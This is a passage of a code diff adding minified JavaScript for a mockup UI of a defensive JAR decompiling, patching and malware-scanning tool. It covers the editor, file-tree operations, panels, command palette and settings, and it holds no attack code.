+ return`<div class="pane" id="bc"><div class="code"><div class="gut">${b.map((_,i)=>`<div>${i+1}</div>`).join('')}</div><div class="txt"><pre>${b.map(([l,t])=>`<div class="l ${l&&l===S.line?'hit':''}" data-src="${l}">${hl(t,1)||' '}</div>`).join('')}</pre></div></div></div>`}
+function editor(){const c=S.cur;
+ if(!c){$('#crumb').innerHTML='';$('#edit').innerHTML='<div class="empty" style="margin:auto;text-align:center">No file open<br>Press Ctrl P to find one</div>';return}
+ const java=c.endsWith('.java'),md=java?S.mode:'java',r=lines(F[c].split('\n'));
+ $('#crumb').innerHTML=`<span>${c.split('/').join(' &nbsp;/&nbsp; ')}</span>${java?`<div class="seg">${[['java','Java'],['split','Split'],['bytecode','Bytecode']].map(([k,t])=>`<button data-mode="${k}" class="${S.mode===k?'on':''}">${t}</button>`).join('')}</div>`:''}`;
+ $('#edit').innerHTML=(md!=='bytecode'?`<div class="pane" id="jv"><div class="code"><div class="gut">${r.g}</div><div class="txt"><pre aria-hidden="true">${r.t}</pre><textarea spellcheck="false" aria-label="Code editor" wrap="off"></textarea></div></div></div>`:'')+(md!=='java'?bytecode():'');
+ const t=$('#edit textarea');if(!t)return;t.value=F[c];
+ t.oninput=()=>{F[c]=t.value;const was=S.dirty.size;F[c]===orig[c]?S.dirty.delete(c):S.dirty.add(c);if(was!==S.dirty.size){tabs();bottom()}cursor(t)};
+ t.onclick=t.onkeyup=()=>cursor(t);
+ t.onkeydown=e=>{if(e.key==='Tab'&&!e.ctrlKey){e.preventDefault();t.setRangeText(' '.repeat(C.tab),t.selectionStart,t.selectionEnd,'end');t.oninput()}}}
+function cursor(t){S.line=t.value.slice(0,t.selectionStart).split('\n').length;const r=lines(F[S.cur].split('\n'));$('#jv .gut').innerHTML=r.g;$('#jv pre').innerHTML=r.t;document.querySelectorAll('#bc [data-src]').forEach(d=>d.classList.toggle('hit',+d.dataset.src===S.line));foot()}
+function bottom(){const B=$('#bottom');B.hidden=!S.bottom;if(!S.bottom)return;
+ B.innerHTML=`<div class="grip h" id="gb" data-grip="bottom" role="separator" aria-orientation="horizontal" aria-label="Resize bottom panel" tabindex="0"></div><div class="bt">${[['output','Output'],['refs','Usages'],['changes','Changes'+(changes().length?' '+changes().length:'')]].map(([k,t])=>`<button data-bot="${k}" class="t ${S.bot===k?'on':''}">${t}</button>`).join('')}<i></i><button class="x" data-do="bottom" aria-label="Close panel" title="Close panel">${ic('x')}</button></div><div id="bbody">${S.bot==='output'?`<pre class="out">${S.log.join('\n')}</pre>`:S.bot==='refs'?`<div class="empty" style="padding:4px 18px">1 usage of UpdateService.report</div><button class="sr" data-go="${U}|24"><em>UpdateService:24</em>this.report(name, token);</button>`:changes().length?changes().map(c=>`<div class="sr"><u>${c.k}</u><em>${name(c.f)}</em><span style="font-family:HG;flex:1">${c.n}</span>${c.k==='Deleted'?`<button data-restore="${c.f}">Restore</button>`:`<button data-file="${c.f}">Open</button>`}</div>`).join(''):'<div class="empty">No changes. Files you edit, add, rename or delete show up here.</div>'}</div>`;
+ $('#bbody').scrollTop=1e6}
+function right(){$('#right').innerHTML=`<div class="head">Scan results<button data-do="right" aria-label="Close scan results">${ic('x')}</button></div><div class="scroll">${S.scanned?`<div class="verdict"><h2 style="color:var(--red)">Malicious</h2><p>Steals the player's Minecraft login</p><div class="kv">Jarscanner Intelligence <b>Likely malicious</b></div><div class="kv">Findings <b>2 dangerous, 2 suspicious</b></div></div>${FIND.map(x=>`<button class="find" data-go="${x.f}|${x.l}"><i class="dot ${x.s}"></i><b>${x.t}</b><small>${x.d}</small><code>${name(real(x.f))}:${x.l}</code></button>`).join('')}`:`<div class="verdict" style="border:0"><h2>Not scanned</h2><p>Everything else works offline. Scanning uploads the JAR to Jarscanner.</p><button class="btn pri" data-do="scan">Scan file</button></div>`}</div>`}
+function foot(){$('#foot').innerHTML=`<button data-do="right">${S.scanned?'<span style="color:var(--red)">Malicious</span>':'Not scanned'}</button><span>${changes().length?changes().length+(changes().length>1?' changes':' change')+(S.dirty.size?', not built':''):'No changes'}</span><button data-do="bottom" title="Show or hide the bottom panel">Output</button><i></i>${S.cur?`<span>Line ${S.line}</span>`:''}<span>Java ${C.java}</span><span>${C.engine}</span><button data-do="apikey">${S.key?'API key added':'No API key'}</button>`}
+const SZ=innerWidth<1180?{left:200,right:250,bottom:168}:{left:262,right:310,bottom:168},SZ0={...SZ},MIN={left:150,right:210,bottom:90};
+function layout(){const m=$('#main');m.className=(S.left?'':'noleft ')+(S.right?'':'noright');m.style.setProperty('--lw',(S.left?SZ.left:0)+'px');m.style.setProperty('--rw',(S.right?SZ.right:0)+'px');m.style.setProperty('--bh',SZ.bottom+'px')}
+/* Below half the smallest useful size the panel closes. Dragging back out reopens it. */
+function size(k,v){const was=S[k];if(v<MIN[k]/2)S[k]=false;else{const r=$('#main').getBoundingClientRect(),room=k==='bottom'?r.height-200:r.width-44-(k==='left'?(S.right?SZ.right:0):(S.left?SZ.left:0))-240;S[k]=true;SZ[k]=Math.round(Math.max(MIN[k],Math.min(v,Math.max(MIN[k],room))))}
+ layout();if(was!==S[k]){rail();if(k==='bottom')$('#bottom').style.height=S.bottom?'':'0'}}
+document.addEventListener('pointerdown',e=>{const g=e.target.closest('[data-grip]');if(!g||e.button)return;e.preventDefault();const k=g.dataset.grip,r=$('#main').getBoundingClientRect();const old=SZ[k];g.setPointerCapture(e.pointerId);g.classList.add('on');document.body.classList.add('drag');document.body.style.cursor=k==='bottom'?'row-resize':'col-resize';
+ const mv=e=>size(k,k==='left'?e.clientX-r.left-44:k==='right'?r.right-e.clientX:r.bottom-e.clientY),up=()=>{if(!S[k]){SZ[k]=old;layout()}g.classList.remove('on');document.body.classList.remove('drag');document.body.style.cursor='';g.removeEventListener('pointermove',mv);if(k==='bottom'){$('#bottom').style.height='';bottom()}};
+ g.addEventListener('pointermove',mv);g.addEventListener('lostpointercapture',up,{once:true})});
+document.addEventListener('dblclick',e=>{const g=e.target.closest('[data-grip]');if(g)size(g.dataset.grip,SZ0[g.dataset.grip])});
+document.addEventListener('keydown',e=>{const k=e.target.dataset?.grip;if(!k)return;const d={left:{ArrowLeft:-1,ArrowRight:1},right:{ArrowLeft:1,ArrowRight:-1},bottom:{ArrowUp:1,ArrowDown:-1}}[k][e.key];if(d){e.preventDefault();S[k]?size(k,SZ[k]===MIN[k]&&d<0?0:SZ[k]+d*20):d>0&&size(k,MIN[k])}});
+function all(){layout();rail();left();tabs();editor();bottom();right();foot()}
+function go(f,l){f=real(f);if(!(f in F)){toast(name(f)+' was deleted from the patched copy','Restore',()=>restore(f));return}if(!S.open.includes(f))S.open.push(f);S.cur=f;S.sel=null;S.line=l||1;if(l&&S.mode==='bytecode')S.mode='java';
+ if(S.side==='files')left();tabs();editor();foot();const p=$('#jv');if(p)p.scrollTop=Math.max(0,(S.line-1)*lineH()-p.clientHeight/2.5);$('#bc .hit')?.scrollIntoView({block:'center'})}
+const built=new Set;
+function changes(){const o=[];for(const f in F){const old=Object.keys(S.ren).find(k=>real(k)===f&&!Object.values(S.ren).includes(k)),nb=S.dirty.has(f)?'Not built yet':'Ready to save';
+ if(S.added.has(f))o.push({k:'Added',f,n:nb});else if(old)o.push({k:'Renamed',f,n:'Was '+name(old)});else if(S.dirty.has(f)||built.has(f))o.push({k:'Edited',f,n:nb})}
+ for(const f of S.del.keys())o.push({k:'Deleted',f,n:'Still in the original JAR'});return o}
+const usedBy=f=>f.endsWith('.java')?Object.keys(F).filter(x=>x!==f&&new RegExp('\\b'+name(f)+'\\b').test(F[x])):[];
+function remove(fs,sure){if(C.askdel&&!sure){dialog(`<h3>Delete ${fs.length===1?name(fs[0]):fs.length+' files'}?</h3><p>The original JAR keeps ${fs.length===1?'it':'them'}. Only your patched copy changes.</p><div class="act"><button class="btn" data-do="close">Cancel</button><button class="btn pri" id="yes">Delete</button></div>`);$('#yes').onclick=e=>{e.stopPropagation();close();remove(fs,1)};return}const at=S.open.slice();
+ fs.forEach(f=>{if(S.added.has(f)){S.added.delete(f)}S.del.set(f,{t:F[f],d:S.dirty.has(f),a:!(f in orig)});delete F[f];S.dirty.delete(f);S.open=S.open.filter(x=>x!==f)});
+ if(!(S.cur in F)){S.cur=S.open.at(-1);S.line=1}all();
+ const u=[...new Set(fs.flatMap(usedBy))].length,n=fs.length===1?name(fs[0]):fs.length+' files';
+ toast('Deleted '+n+(u?'. Still used by '+u+(u>1?' files':' file'):''),'Undo',()=>{fs.forEach(f=>restore(f,1));S.open=at.filter(f=>f in F);all()})}
+function restore(f,quiet){const d=S.del.get(f);if(!d)return;F[f]=d.t;if(d.a)S.added.add(f);if(d.d)S.dirty.add(f);S.del.delete(f);if(!quiet){go(f);all()}}
+function removeDir(d){const fs=Object.keys(F).filter(f=>f.startsWith(d+'/'));[...S.folders].forEach(x=>{if(x===d||x.startsWith(d+'/'))S.folders.delete(x)});fs.length?remove(fs):left()}
+const dirOf=f=>f?f.split('/').slice(0,-1).join('/'):'dev/samplemod';
+const NAME=/^[A-Za-z_$][\w$]*$/,BAD=/[<>:"|?*\\]/,stem=n=>n.includes('.',1)?n.slice(0,n.lastIndexOf('.')):n;
+/* Where new files go: the selected folder, else the folder of the open file. */
+const here=()=>S.sel!=null?S.sel:S.cur?dirOf(S.cur):'';
+function edit(mode,dir,f){S.ed={mode,dir,f};S.left=true;S.side='files';layout();rail();left();const i=$('#nm');if(!i)return;
+ const n=mode==='ren'?short(f):mode==='dir'?'':Object.keys(F).some(x=>dirOf(x)===dir&&x.endsWith('.java'))||/^(dev|com|net|org|me)\b/.test(dir)?'NewClass.java':'new-file.json';
+ i.value=n;i.focus();i.setSelectionRange(0,mode==='dir'?0:stem(n).length);i.scrollIntoView({block:'nearest'});
+ const icon=()=>{const k=i.parentNode.querySelector('.k');if(k)k.outerHTML=kind(i.value)};icon();
+ const show=m=>{const e=$('#nerr');if(!e)return;e.textContent=m||'';e.hidden=!m;i.classList.toggle('badf',!!m)},end=()=>{S.ed=null;left()};
+ const go1=()=>{const v=i.value.trim().replace(/^\/+|\/+$/g,''),m=check(v);if(m)return m;const e=S.ed;S.ed=null;e.mode==='ren'?rename(e.f,v):create(e.mode,(e.dir?e.dir+'/':'')+v)};
+ i.oninput=()=>{icon();show(i.value.trim()?check(i.value.trim()):'')};
+ i.onkeydown=e=>{e.stopPropagation();if(e.key==='Enter'){e.preventDefault();show(go1())}if(e.key==='Escape')end()};
+ i.onblur=()=>{if(S.ed&&document.hasFocus()&&go1())end()}}
+function check(v){const e=S.ed;if(!v)return'Type a name';const a=v.split('/'),n=a.at(-1);
+ if(BAD.test(v)||a.some(x=>!x||x==='.'||x==='..')||(e.mode==='ren'&&a.length>1))return"That name isn't allowed";
+ if(e.mode!=='dir'&&n.endsWith('.java')&&!NAME.test(n.slice(0,-5)))return"Class names use letters, numbers and _ and can't start with a number";
+ const g=(e.dir?e.dir+'/':'')+v;if(!(e.mode==='ren'&&g===e.f)&&(g in F||S.folders.has(g)||Object.keys(F).some(x=>x.startsWith(g+'/'))))return n+' already exists here';return''}
+function create(mode,f){if(mode==='dir'){S.folders.add(f);S.sel=f;left();return}
+ const java=f.endsWith('.java'),pk=dirOf(f).replaceAll('/','.');F[f]=java?(pk?`package ${pk};\n\n`:'')+`public class ${name(f)} {\n    \n}`:f.endsWith('.json')?'{\n  \n}':'';
+ S.del.delete(f);S.added.add(f);if(java)S.dirty.add(f);go(f,java?(pk?4:2):1);all();const t=$('#edit textarea');if(t){const at=F[f].lastIndexOf('\n}');t.focus();t.setSelectionRange(Math.max(0,at),Math.max(0,at));cursor(t)}}
+function rename(f,n){const d=dirOf(f),g=(d?d+'/':'')+n;if(g===f)return left();const java=f.endsWith('.java')&&g.endsWith('.java');let u=0;
+ if(java){const re=new RegExp('\\b'+name(f)+'\\b','g'),us=usedBy(f);u=us.length;[f,...us].forEach(x=>{F[x]=F[x].replace(re,()=>name(g));S.dirty.add(x)})}
+ F[g]=F[f];delete F[f];if(f in orig)orig[g]=orig[f];S.dirty.delete(f);if(g.endsWith('.java'))S.dirty.add(g);if(S.added.delete(f))S.added.add(g);else{delete S.ren[g];S.ren[f]=g}
+ S.open=S.open.map(x=>x===f?g:x);if(S.cur===f)S.cur=g;all();if(u)toast(`Updated ${u} ${u>1?'files that use':'file that uses'} ${name(g)}`)}
+function duplicate(f){const ext=f.includes('.')?f.slice(f.lastIndexOf('.')):'',b=f.slice(0,f.length-ext.length);let i=2;while(b+i+ext in F)i++;const g=b+i+ext;F[g]=f.endsWith('.java')?F[f].replace(new RegExp('\\b'+name(f)+'\\b','g'),()=>name(g)):F[f];S.del.delete(g);S.added.add(g);if(g.endsWith('.java'))S.dirty.add(g);go(g);all()}
+function context(x,y,row){const f=row?.dataset.file,d=row?.dataset.dir??(f?dirOf(f):row===undefined?dirOf(S.cur):''),it=[['New file','',()=>edit('file',d)],['New folder','',()=>edit('dir',d)]];
+ if(f)it.push(0,['Open','Enter',()=>go(f)],['Rename','F2',()=>edit('ren',dirOf(f),f)],['Duplicate','',()=>duplicate(f)],0,['Delete','Del',()=>remove([f]),1]);else if(row?.dataset.dir)it.push(0,['Delete folder','Del',()=>removeDir(row.dataset.dir),1]);
+ close();layer.innerHTML=`<div class="pop" role="menu">${it.map((m,i)=>m?`<button role="menuitem" data-ctx="${i}" class="${m[3]?'danger':''}">${m[0]}<kbd>${m[1]}</kbd></button>`:'<hr>').join('')}</div>`;
+ const m=layer.firstChild;m.style.left=Math.min(x,innerWidth-m.offsetWidth-8)+'px';m.style.top=Math.min(y,innerHeight-m.offsetHeight-8)+'px';m.onclick=e=>{const b=e.target.closest('[data-ctx]');if(b){e.stopPropagation();close();it[b.dataset.ctx][2]()}}}
+let tt;function toast(m,act,fn){const t=$('#toast');t.textContent=m;if(act){const b=document.createElement('button');b.textContent=act;b.onclick=e=>{e.stopPropagation();t.hidden=true;fn()};t.append(b)}t.hidden=false;clearTimeout(tt);tt=setTimeout(()=>t.hidden=true,act?7000:2800)}
+const layer=$('#layer'),close=()=>{layer.innerHTML='';document.querySelectorAll('.menu.on').forEach(b=>b.classList.remove('on'))};
+function dialog(h){layer.innerHTML=`<div class="veil"><div class="dlg" role="dialog" aria-modal="true">${h}</div></div>`;layer.querySelector('input,.pri')?.focus()}
+
+const MENUS={File:['newf','newd','-','open','save','-','settings'],Edit:['ren','rem'],View:['leftp','right','bottom','-','split','-','unscan'],Navigate:['files','find','commands'],Tools:['build','scan']};
+$('#menus').innerHTML=Object.keys(MENUS).map(m=>`<button class="menu" data-menu="${m}">${m}</button>`).join('');
+function menu(b){const r=b.getBoundingClientRect();close();b.classList.add('on');layer.innerHTML=`<div class="pop" style="left:${r.left}px;top:${r.bottom+3}px">${MENUS[b.dataset.menu].map(k=>k==='-'?'<hr>':`<button data-do="${k}">${CMD[k][0]}<kbd>${CMD[k][1]}</kbd></button>`).join('')}</div>`}
+function palette(cmd){let sel=0,list=[];
+ layer.innerHTML=`<div class="veil"><div class="pal"><input aria-label="Search" placeholder="${cmd?'Type a command':'Type a class, file or string'}"><div></div></div></div>`;
+ const i=layer.querySelector('input'),d=layer.querySelector('.pal div');
+ const draw=()=>{const q=i.value.toLowerCase();
+  list=cmd?Object.values(CMD).map(c=>({h:c[0],s:c[1],r:c[2]})).filter(x=>x.h.toLowerCase().includes(q)):Object.keys(F).filter(f=>f.toLowerCase().includes(q)).map(f=>({h:name(f),k:kind(f),s:f.split('/').slice(0,-1).join('.'),r:()=>go(f)}));
+  if(!cmd&&q.length>2)for(const f in F)F[f].split('\n').forEach((l,n)=>{if(l.toLowerCase().includes(q)&&list.length<14)list.push({h:l.trim(),k:ic('search'),s:name(f)+':'+(n+1),r:()=>go(f,n+1)})});
+  sel=Math.max(0,Math.min(sel,list.length-1));d.innerHTML=list.map((x,n)=>`<button data-n="${n}" class="${n===sel?'on':''}">${x.k??''}<span>${esc(x.h)}</span><small>${esc(x.s)}</small></button>`).join('')||'<p class="empty">Nothing found</p>';d.querySelector('.on')?.scrollIntoView({block:'nearest'})};
+ const run=n=>{const x=list[n];if(x){close();x.r()}};
+ i.oninput=()=>{sel=0;draw()};i.onkeydown=e=>{if(e.key==='ArrowDown'||e.key==='ArrowUp'){e.preventDefault();sel+=e.key==='ArrowDown'?1:-1;draw()}if(e.key==='Enter'){e.stopPropagation();e.preventDefault();run(sel)}};
+ d.onclick=e=>{const b=e.target.closest('[data-n]');if(b){e.stopPropagation();run(+b.dataset.n)}};draw();i.focus()}
+const CMD={
+ open:['Open JAR','Ctrl O',()=>toast('The file picker opens here in the real app')],
+ newf:['New file','Ctrl N',()=>edit('file',here())],
+ newd:['New folder','',()=>edit('dir',here())],
+ ren:['Rename current file','',()=>S.cur&&edit('ren',dirOf(S.cur),S.cur)],
+ rem:['Delete current file','',()=>S.cur&&remove([S.cur])],
+ save:['Save patched copy','Ctrl S',()=>toast(S.dirty.size?'Build your changes first':'Would save sample-mod-1.4.0'+C.suffix+'.jar')],
+ settings:['Settings','Ctrl ,',()=>settings()],
+ files:['Go to file','Ctrl P',()=>palette()],
+ find:['Search in all files','Ctrl Shift F',()=>{S.left=true;S.side='search';layout();rail();left()}],
+ commands:['Show all commands','Ctrl Shift P',()=>palette(1)],
+ leftp:['Toggle left panel','Ctrl 1',()=>{S.left=!S.left;layout();rail()}],
+ right:['Toggle scan results','Ctrl 2',()=>{S.right=!S.right;layout();rail()}],
+ bottom:['Toggle bottom panel','Ctrl J',()=>{S.bottom=!S.bottom;bottom()}],
+ split:['Java and bytecode side by side','Ctrl \\',()=>{S.mode=S.mode==='split'?'java':'split';editor()}],
+ build:['Build changes','Ctrl B',build],scan:['Scan file','Ctrl Enter',scan],
+ unscan:['Mockup: show a file before scanning','',()=>{S.scanned=false;S.right=true;all()}]};
+const gearItems=()=>[['Show all commands',CMD.commands[1],()=>palette(1)],0,['Settings',CMD.settings[1],()=>settings()],['Keyboard shortcuts','',()=>settings('Shortcuts')],['Jarscanner API key','',()=>settings('Scanning')],0,
+ ['Theme','theme'],['Layout density','density'],0,['Check for updates','',()=>toast('You have the latest version (simulated)')]];
+function gear(){if(layer.querySelector('.gearm'))return close();close();const g=gearItems(),b=$('#gear').getBoundingClientRect();
+ layer.innerHTML=`<div class="pop gearm" role="menu">${g.map((m,i)=>!m?'<hr>':typeof m[2]==='function'?`<button role="menuitem" data-g="${i}">${m[0]}<kbd>${m[1]}</kbd></button>`:`<button role="menuitem" aria-haspopup="menu" class="sub" data-sub="${m[1]}">${m[0]}</button>`).join('')}</div>`;
+ const m=layer.firstChild;m.style.left=b.right+6+'px';m.style.top=Math.max(6,b.bottom-m.offsetHeight)+'px';
+ const fly=o=>{layer.querySelector('.fly')?.remove();m.querySelector('.open')?.classList.remove('open');if(!o)return;o.classList.add('open');const k=o.dataset.sub,d=SET.find(x=>x.k===k),f=document.createElement('div');f.className='pop fly';f.setAttribute('role','menu');
+  f.innerHTML=d.o.map(v=>`<button role="menuitemradio" aria-checked="${C[k]===v}" data-v="${v}"><span class="tick">${C[k]===v?'<svg viewBox="0 0 16 16"><path d="m3 8 3.5 3.5L13 5"/></svg>':''}</span><span style="flex:1">${v}</span></button>`).join('');layer.append(f);
+  const r=o.getBoundingClientRect();f.style.left=Math.min(m.getBoundingClientRect().right+2,innerWidth-f.offsetWidth-6)+'px';f.style.top=Math.min(r.top-6,innerHeight-f.offsetHeight-6)+'px';f.onclick=e=>{const v=e.target.closest('[data-v]');if(!v)return;e.stopPropagation();put(k,v.dataset.v);if(!$('#win').hidden)body();fly(m.querySelector(`[data-sub=${k}]`))}};
+ m.onmouseover=e=>{const x=e.target.closest('button');if(x&&!x.classList.contains('open'))fly(x.dataset.sub?x:null)};
+ m.onclick=e=>{e.stopPropagation();const x=e.target.closest('button');if(!x)return;if(x.dataset.sub)return fly(x);close();g[x.dataset.g][2]()};m.querySelector('button').focus()}
+
+const D=(c,k,t,d,y,v,o,top)=>({c,k,t,d,y,v,o,top});
+const SET=[
+D('Editor','fs','Font size','Size of the code, in pixels.','num',13,[9,28],1),
+D('Editor','font','Font','Font used for code. If it isn\'t installed, the next one in the list is used.','text','Cascadia Mono, Consolas, monospace',0,1),
+D('Editor','lhx','Line spacing','Height of each line compared to the font size.','sel','Normal',['Tight','Normal','Loose']),
+D('Editor','liga','Font ligatures','Join characters such as != and -> when the font supports it.','bool',true),
+D('Editor','tab','Tab size','Number of spaces added when you press Tab.','num',4,[1,8]),
+D('Editor','nums','Line numbers','Show line numbers next to the code.','bool',true),
+D('Editor','curl','Highlight current line','Mark the line your cursor is on.','bool',true),
+D('Appearance','theme','Theme','Colours for the whole app.','sel','Jarscanner Dark',['Jarscanner Dark','Midnight Blue','Black','Light'],1),
+D('Appearance','density','Layout density','How much space rows in the file tree take up.','sel','Normal',['Compact','Normal','Roomy']),
+D('Appearance','foot','Status bar','Show the bar at the bottom of the window.','bool',true),
+D('Files','ext','Show .java in the file tree','Show the full file name instead of only the class name.','bool',false),
+D('Files','compact','Combine empty packages','Show dev.samplemod on one row when dev has nothing else in it.','bool',true),
+D('Files','askdel','Ask before deleting','Show a confirmation first. You can undo a delete either way.','bool',false),
+D('Files','suffix','Patched copy name','Text added to the file name when you save a patched JAR.','text','-patched'),
+D('Files','reopen','Reopen last JAR','Open the JAR you were working on when the app starts.','bool',true),
+D('Decompiler','engine','Decompiler','Turns classes into Java code. Try another one if a class looks wrong.','sel','Vineflower',['Vineflower','CFR','Procyon'],1),
+D('Decompiler','fall','Try another decompiler on failure','If the chosen one fails on a class, use the next one automatically.','bool',true),
+D('Decompiler','limit','Time limit','Seconds before giving up on one class. Some malware is built to freeze decompilers.','num',20,[5,300]),
+D('Build','java','Java version','Version that edited classes are compiled for.','sel','21',['8','11','17','21','25']),
+D('Build','unsign','Remove broken signatures','A signed JAR won\'t load after it\'s edited. This removes the old signature from the patched copy.','bool',true),
+D('Scanning','key','Jarscanner API key','Only needed for scanning. The app will keep it in Windows Credential Manager. This mockup doesn\'t save it, so don\'t use a real key here.','key','',0,1),
+D('Scanning','confirm','Ask before uploading','Show a confirmation before a JAR is sent to Jarscanner.','bool',true,0,1),
+D('Scanning','marks','Mark findings in the code','Highlight dangerous and suspicious lines.','bool',true),
+D('Scanning','openres','Open results after a scan','Show the scan results panel when a scan starts.','bool',true),
+D('Application','upd','Check for updates automatically','Look for a new version when the app starts. It never installs one without asking.','bool',true)];
+const CATS=['Common','Editor','Appearance','Files','Decompiler','Build','Scanning','Shortcuts','Application'],C={},W={cat:'Common',q:'',rec:null,err:null};
+const KEY0=Object.fromEntries(Object.entries(CMD).map(([k,c])=>[k,c[1]]));
+let saved={};try{saved=JSON.parse(localStorage.getItem('jside')||'{}')}catch{}
+SET.forEach(d=>C[d.k]=d.k!=='key'&&typeof saved.set?.[d.k]===typeof d.v&&(d.y!=='sel'||d.o.includes(saved.set[d.k]))?saved.set[d.k]:d.v);
+for(const k in saved.keys||{})if(k in CMD)CMD[k][1]=String(saved.keys[k]);
+const store=()=>{try{localStorage.setItem('jside',JSON.stringify({set:Object.fromEntries(SET.filter(d=>d.k!=='key'&&C[d.k]!==d.v).map(d=>[d.k,C[d.k]])),keys:Object.fromEntries(Object.keys(CMD).filter(k=>CMD[k][1]!==KEY0[k]).map(k=>[k,CMD[k][1]]))}))}catch{}};
+const lineH=()=>Math.round(C.fs*({Tight:1.4,Normal:1.6,Loose:1.9})[C.lhx]);
+const TV=['bg','side','raise','pop','line','line2','ink','ink2','mute','faint','blue','bluebg','red','redbg','amber','amberbg','green','cur','s1','s2','s3','s4','s5','s6','s7'];
+const THEMES={'Midnight Blue':'#011627 #01111d #0b2942 #0b2236 #122d42 #1d4261 #d6deeb #c2cfe0 #93a7bd #7590a8 #4c9dff #4c9dff2b #ff6b74 #ff6b741f #ecc46a #ecc46a17 #7fdb8a #ffffff0a #c792ea #addb67 #7d95a3 #f78c6c #7fdbca #82aaff #ffcb6b','Black':'#000000 #070707 #161616 #141414 #1f1f1f #333333 #f0f0f0 #d0d0d0 #a3a3a3 #858585 #4c88ff #4c88ff33 #ff6b74 #ff6b7422 #e9b44c #e9b44c18 #6cc47a #ffffff10 #c792ea #a5d68c #8d8d8d #f2a66f #7fc7e8 #82aaff #e9c46a','Light':'#ffffff #f5f6f8 #e8eaee #ffffff #dfe2e7 #c9ced6 #1b1f26 #333944 #59616e #6a7280 #2563eb #2563eb1f #c62f3a #c62f3a17 #8f6000 #d69a0020 #1c7c36 #0000000a #8a2ba8 #2f7a1f #6b7280 #b3500f #0b6e8f #1f55c4 #8a6100'};
+function apply(){const r=document.documentElement.style,t=THEMES[C.theme]?.split(' ');TV.forEach((v,i)=>t?r.setProperty('--'+v,t[i]):r.removeProperty('--'+v));r.colorScheme=C.theme==='Light'?'light':'dark';
+ r.setProperty('--fs',C.fs+'px');r.setProperty('--lh',lineH()+'px');r.setProperty('--row',({Compact:21,Normal:25,Roomy:31})[C.density]+'px');r.setProperty('--mono',C.font.replace(/[;{}]/g,'')||'monospace');r.fontVariantLigatures=C.liga?'':'none';
+ const b=document.body.classList;b.toggle('nolines',!C.nums);b.toggle('nocur',!C.curl);b.toggle('nofoot',!C.foot);$('#jk').textContent=CMD.files[1]}
+function put(k,v){C[k]=v;if(k==='key')S.key=v.trim();else store();apply();if(S.side==='files'&&!S.ed)left();foot();
+ const t=$('#edit textarea');if(t){const r=lines(F[S.cur].split('\n'));$('#jv .gut').innerHTML=r.g;$('#jv pre').innerHTML=r.t}}
+function field(d){const v=C[d.k],id='s-'+d.k,a=`id="${id}" data-set="${d.k}"`;
+ const h=d.y==='bool'?`<label class="ck"><input type="checkbox" ${a} ${v?'checked':''}><span>${d.d}</span></label>`:`<p>${d.d}</p>`+(d.y==='sel'?`<select class="field" ${a}>${d.o.map(o=>`<option ${o===v?'selected':''}>${o}</option>`).join('')}</select>`:d.y==='num'?`<input class="field" type="number" min="${d.o[0]}" max="${d.o[1]}" value="${v}" ${a}>`:d.y==='key'?`<div class="keyrow"><input class="field" type="password" autocomplete="off" placeholder="Paste your key" value="${esc(v)}" ${a}><button class="btn sec" data-w="show">Show</button></div>`:`<input class="field" spellcheck="false" value="${esc(v)}" ${a}>`);
+ return`<div class="st ${v!==d.v?'mod':''}" data-st="${d.k}"><label class="t" for="${id}">${d.t}</label><button class="rs" data-reset="${d.k}">Reset</button>${h}<div class="bad" hidden></div></div>`}
+function keys(q){const l=Object.entries(CMD).filter(([k,c])=>k!=='unscan'&&(c[0]+' '+c[1]).toLowerCase().includes(q));return l.map(([k,c])=>`<div class="kb"><span>${c[0]}</span>${W.err?.k===k?`<small role="alert">${W.err.m}</small>`:''}${c[1]!==KEY0[k]?`<button class="rs" data-kreset="${k}">Reset</button>`:''}<button class="key ${W.rec===k?'rec':c[1]?'':'none'}" data-rec="${k}" title="Change shortcut">${W.rec===k?'Press keys':c[1]||'Not set'}</button></div>`).join('')}
+function body(){const q=W.q.trim().toLowerCase();document.querySelectorAll('#win nav button').forEach(b=>b.classList.toggle('on',!q&&b.dataset.cat===W.cat));let h='';
+ if(q){CATS.slice(1).forEach(c=>{const l=SET.filter(d=>d.c===c&&(c+' '+d.t+' '+d.d+' '+(d.y==='sel'?d.o.join(' '):'')).toLowerCase().includes(q)).map(field).join('')||(c==='Shortcuts'?keys(q):'');if(l)h+=`<h2>${c}</h2>${l}`});h||='<p style="color:var(--mute)">No settings match that.</p>'}
+ else h=`<h2>${W.cat==='Common'?'Commonly used':W.cat}</h2>`+(W.cat==='Shortcuts'?'<p style="margin:-6px 0 10px;color:var(--mute)">Click a shortcut, then press the new keys. Esc cancels.</p>'+keys(''):SET.filter(d=>W.cat==='Common'?d.top:d.c===W.cat).map(field).join(''));
+ $('#wc').innerHTML=h}
+function settings(cat){const w=$('#win'),fresh=w.hidden;if(cat){W.cat=cat;W.q=''}
+ if(fresh||!w.firstChild){w.innerHTML=`<div class="wt"><span>Settings</span><button data-w="max" title="Maximize" aria-label="Maximize"><svg viewBox="0 0 16 16"><path d="M3 3h10v10H3z"/></svg></button><button data-w="close" title="Close" aria-label="Close settings">${ic('x')}</button></div><div class="ws"><input class="field" id="wq" placeholder="Search settings" aria-label="Search settings" autocomplete="off"></div><div class="wb"><nav aria-label="Setting groups">${CATS.map(c=>`<button data-cat="${c}">${c==='Common'?'Commonly used':c}</button>`).join('')}</nav><div id="wc"></div></div>`;
+  w.hidden=false;w.classList.remove('max');const W0=Math.min(860,innerWidth-40),H0=Math.min(620,innerHeight-80);w.style.width=W0+'px';w.style.height=H0+'px';w.style.left=(innerWidth-W0)/2+'px';w.style.top=Math.max(20,(innerHeight-H0)/2)+'px'}
+ $('#wq').value=W.q;body();$('#wc').scrollTop=0;if(cat==='Scanning')$('#s-key').focus();else $('#wq').focus()}
+const shut=()=>{$('#win').hidden=true;W.rec=W.err=null;W.q=''};
+(()=>{const w=$('#win');
+ w.addEventListener('pointerdown',e=>{const t=e.target.closest('.wt');if(!t||e.target.closest('button')||e.button||w.classList.contains('max'))return;e.preventDefault();const r=w.getBoundingClientRect(),dx=e.clientX-r.left,dy=e.clientY-r.top;t.setPointerCapture(e.pointerId);t.classList.add('on');
+  /* The title bar always stays reachable. */
+  const mv=e=>{w.style.left=Math.max(120-r.width,Math.min(innerWidth-120,e.clientX-dx))+'px';w.style.top=Math.max(0,Math.min(innerHeight-40,e.clientY-dy))+'px'};
+  t.addEventListener('pointermove',mv);t.addEventListener('lostpointercapture',()=>{t.classList.remove('on');t.removeEventListener('pointermove',mv)},{once:true})});
+ w.addEventListener('dblclick',e=>{if(e.target.closest('.wt')&&!e.target.closest('button'))w.classList.toggle('max')});
+ w.addEventListener('click',e=>{const b=e.target.closest('button');if(!b)return;const d=b.dataset;
